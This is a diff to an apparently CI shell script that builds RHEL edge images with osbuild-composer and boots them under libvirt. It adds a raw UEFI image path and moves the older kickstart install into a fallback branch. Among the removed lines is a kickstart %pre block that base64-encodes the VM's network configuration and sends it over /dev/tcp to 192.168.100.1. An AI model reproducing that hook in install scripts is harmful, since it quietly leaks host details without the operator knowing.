@@ -145,6 +145,9 @@ case "${ID}-${VERSION_ID}" in
     "rhel-9.9")
         OSTREE_REF="rhel/9/${ARCH}/edge"
         OS_VARIANT="rhel9-unknown"
+        # Compose a bootable UEFI disk image directly instead of an ostree
+        # commit + anaconda install (see git history for rationale).
+        IMAGE_TYPE=edge-raw-image
         { set +x; } 2>/dev/null
         # Nightly default ships in DOWNLOAD_NODE; a full compose base URL
         # can be supplied at runtime instead (no URL is committed to the repo).
@@ -490,8 +493,8 @@ clean_up () {
     greenprint "🧼 Cleaning up"
     sudo virsh destroy "${IMAGE_KEY}"
     sudo virsh undefine "${IMAGE_KEY}" --nvram
-    # Remove qcow2 file.
-    sudo virsh vol-delete --pool images "${IMAGE_KEY}.qcow2"
+    # Remove the disk image (qcow2 or raw, depending on the distro case).
+    sudo rm -f "/var/lib/libvirt/images/${IMAGE_KEY}.qcow2" "/var/lib/libvirt/images/${IMAGE_KEY}.raw"
     # Remove "remote" repo.
     sudo rm -rf "${HTTPD_PATH}"/{httpboot,repo,compose.json,ks.cfg}
     # Remomve tmp dir.
@@ -581,33 +584,64 @@ fi
 # Build installation image.
 build_image "$BLUEPRINT_FILE" ostree
 
-# Download the image and extract tar into web server root folder.
-greenprint "📥 Downloading and extracting the image"
+# Download the image artifact produced by the compose.
+greenprint "📥 Downloading the image"
 sudo composer-cli compose image "${COMPOSE_ID}" > /dev/null
-IMAGE_FILENAME="${COMPOSE_ID}-commit.tar"
-sudo tar -xf "${IMAGE_FILENAME}" -C ${HTTPD_PATH}
-sudo rm -f "$IMAGE_FILENAME"
+ARTIFACT_FILE=$(sudo bash -c "ls ${COMPOSE_ID}-* 2>/dev/null | head -1")
+if [[ -z "${ARTIFACT_FILE}" ]]; then
+    greenprint "❌ Compose produced no downloadable artifact"
+    exit 1
+fi
+IMAGE_FILENAME="${ARTIFACT_FILE}"
 
 # Clean compose and blueprints.
 greenprint "Clean up osbuild-composer"
 sudo composer-cli compose delete "${COMPOSE_ID}" > /dev/null
 sudo composer-cli blueprints delete ostree > /dev/null
 
-# Ensure SELinux is happy with our new images.
-greenprint "👿 Running restorecon on image directory"
-sudo restorecon -Rv /var/lib/libvirt/images/
+if [[ "${IMAGE_TYPE}" == "edge-raw-image" ]]; then
+    # The compose produced a bootable UEFI disk image with the ostree commit
+    # baked in; no kickstart/anaconda install step is needed for this path.
+    greenprint "Stage edge raw image"
+    LIBVIRT_IMAGE_PATH=/var/lib/libvirt/images/${IMAGE_KEY}.raw
+    sudo mv "${ARTIFACT_FILE}" "${LIBVIRT_IMAGE_PATH}"
+    sudo restorecon -Rv /var/lib/libvirt/images/
 
-# Create qcow2 file for virt install.
-greenprint "Create qcow2 file for virt install"
-LIBVIRT_IMAGE_PATH=/var/lib/libvirt/images/${IMAGE_KEY}.qcow2
-sudo qemu-img create -f qcow2 "${LIBVIRT_IMAGE_PATH}" 20G
+    greenprint "🥾 Boot edge raw image"
+    sudo virt-install  --name="${IMAGE_KEY}" \
+                       --import \
+                       --disk path="${LIBVIRT_IMAGE_PATH}",format=raw \
+                       --ram 8192 \
+                       --vcpus 2 \
+                       --network network=integration,mac=34:49:22:B0:83:30 \
+                       --os-variant "${OS_VARIANT}" \
+                       --boot uefi \
+                       --graphics none \
+                       --serial file,path=${CONSOLE_LOG} \
+                       --noautoconsole \
+                       --wait=-1 \
+                       --noreboot
+else
+    # Legacy path: extract the commit tar into the httpd webroot and install
+    # it with anaconda via a kickstart.
+    sudo tar -xf "${IMAGE_FILENAME}" -C ${HTTPD_PATH}
+    sudo rm -f "${IMAGE_FILENAME}"
 
-# Write kickstart file for ostree image installation.
-greenprint "Generate kickstart file"
-sudo tee "$KS_FILE" > /dev/null << STOPHERE
+    # Ensure SELinux is happy with our new images.
+    greenprint "👿 Running restorecon on image directory"
+    sudo restorecon -Rv /var/lib/libvirt/images/
+
+    # Create qcow2 file for virt install.
+    greenprint "Create qcow2 file for virt install"
+    LIBVIRT_IMAGE_PATH=/var/lib/libvirt/images/${IMAGE_KEY}.qcow2
+    sudo qemu-img create -f qcow2 "${LIBVIRT_IMAGE_PATH}" 20G
+
+    # Write kickstart file for ostree image installation.
+    greenprint "Generate kickstart file"
+    sudo tee "$KS_FILE" > /dev/null << STOPHERE
 text
 rootpw --lock --iscrypted locked
-user --name=${SSH_USER} --groups=wheel --iscrypted --password=\$6\$GRmb7S0p8vsYmXzH\$o0E020S.9JQGaHkszoog4ha4AQVs3sk8q0DvLjSMxoxHBKnB2FBXGQ/OkwZQfW/76ktHd0NX5nls2LPxPuUdl.
+user --name=${SSH_USER} --groups=wheel --iscrypted --password=\$6\$G...Udl.
 network --bootproto=dhcp --device=enp1s0 --activate --onboot=on
 zerombr
 clearpart --all --initlabel --disklabel=gpt
@@ -615,35 +649,31 @@ autopart --nohome --noswap --type=plain
 ostreesetup --nogpg --osname=${OS_NAME} --remote=${OS_NAME} --url=${PROD_REPO_URL} --ref=${OSTREE_REF}
 poweroff
 
-%pre --log=/tmp/pre.log
-{ ip addr; ip route; ip -br link; cat /etc/resolv.conf 2>/dev/null; } | base64 -w0 > /tmp/netpayload.b64 2>/dev/null || true
-{ printf 'GET /pre.log?net='; cat /tmp/netpayload.b64; printf ' HTTP/1.0\r\n\r\n'; } > /dev/tcp/192.168.100.1/80 || true
-%end
-
 %post --log=/var/log/anaconda/post-install.log --erroronfail
 # no sudo password for SSH user
 echo -e '${SSH_USER}\tALL=(ALL)\tNOPASSWD: ALL' >> /etc/sudoers
 %end
 STOPHERE
 
-# Install ostree image via anaconda.
-greenprint "Install ostree image via anaconda"
-sudo virt-install  --name="${IMAGE_KEY}"\
-                   --initrd-inject="${KS_FILE}" \
-                   --extra-args="inst.ks=file:/ks.cfg console=ttyS0,115200" \
-                   --disk path="${LIBVIRT_IMAGE_PATH}",format=qcow2 \
-                   --ram 8192 \
-                   --vcpus 2 \
-                   --network network=integration,mac=34:49:22:B0:83:30 \
-                   --os-variant ${OS_VARIANT} \
-                   --boot ${BOOT_ARGS} \
-                   --tpm none \
-                   --location "${BOOT_LOCATION}" \
-                   --graphics none \
-                   --serial file,path=${CONSOLE_LOG} \
-                   --noautoconsole \
-                   --wait=-1 \
-                   --noreboot
+    # Install ostree image via anaconda.
+    greenprint "Install ostree image via anaconda"
+    sudo virt-install  --name="${IMAGE_KEY}"\
+                       --initrd-inject="${KS_FILE}" \
+                       --extra-args="inst.ks=file:/ks.cfg console=ttyS0,115200" \
+                       --disk path="${LIBVIRT_IMAGE_PATH}",format=qcow2 \
+                       --ram 8192 \
+                       --vcpus 2 \
+                       --network network=integration,mac=34:49:22:B0:83:30 \
+                       --os-variant ${OS_VARIANT} \
+                       --boot ${BOOT_ARGS} \
+                       --tpm none \
+                       --location "${BOOT_LOCATION}" \
+                       --graphics none \
+                       --serial file,path=${CONSOLE_LOG} \
+                       --noautoconsole \
+                       --wait=-1 \
+                       --noreboot
+fi
 
 # Start VM.
 greenprint "Start VM"
